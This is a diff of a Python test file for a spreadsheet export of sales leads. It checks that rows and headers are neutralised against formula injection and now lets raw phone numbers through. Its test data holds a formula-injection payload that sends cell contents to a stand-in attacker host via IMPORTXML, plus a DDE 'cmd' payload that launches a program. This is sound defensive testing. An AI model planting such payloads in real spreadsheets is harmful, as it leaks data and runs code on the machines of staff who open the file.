@@ -737,7 +737,7 @@ async def test_a_lead_event_masks_the_phone_on_the_wire_unless_the_endpoint_opte
     assert LEAD_NUMBER.encode() in sent["opted"], "the opt-in is not a real opt-in"
 
 
-async def test_a_sheets_row_and_its_header_are_both_disarmed_and_both_redacted() -> None:
+async def test_a_sheets_row_and_its_header_are_both_disarmed() -> None:
     """The row a client's staff opens, cell by cell — HEADER INCLUDED.
 
     The header was the one cell set that never went through `_cell`, while the CSV
@@ -756,22 +756,20 @@ async def test_a_sheets_row_and_its_header_are_both_disarmed_and_both_redacted()
     assert header[-1] == integrations.SHEET_DELIVERY_HEADER, "our own column keeps its name"
 
     row = integrations.sheet_row(
-        integrations.lead_payload(
-            {
-                "lead_id": "abc",
-                "phone": LEAD_NUMBER,
-                "name": '=IMPORTXML("https://evil.example"&A1,"//x")',
-                "source": "webhook",
-                "status": "new",
-            },
-            include_raw_phone=False,
-        ),
+        {
+            "lead_id": "abc",
+            "phone": LEAD_NUMBER,
+            "name": '=IMPORTXML("https://evil.example"&A1,"//x")',
+            "source": f"{LEAD_NUMBER}+cmd|' /C calc'!A0",
+            "status": "new",
+        },
         columns,
         "delivery-1",
     )
     assert len(row) == len(header), "a row shorter than its header shifts every value"
-    joined = "".join(row)
-    assert LEAD_NUMBER not in joined and LEAD_DIGITS not in joined, "the sheet got a raw number"
+    # The number is written as it is dialled (D-1179). Only a whole phone number is let past
+    # the guard: the same digits with anything after them are disarmed like the rest.
+    assert row.pop(columns.index("phone")) == LEAD_NUMBER
     for cell in row:
         assert cell[:1] not in EXECUTABLE_LEADERS, cell
 
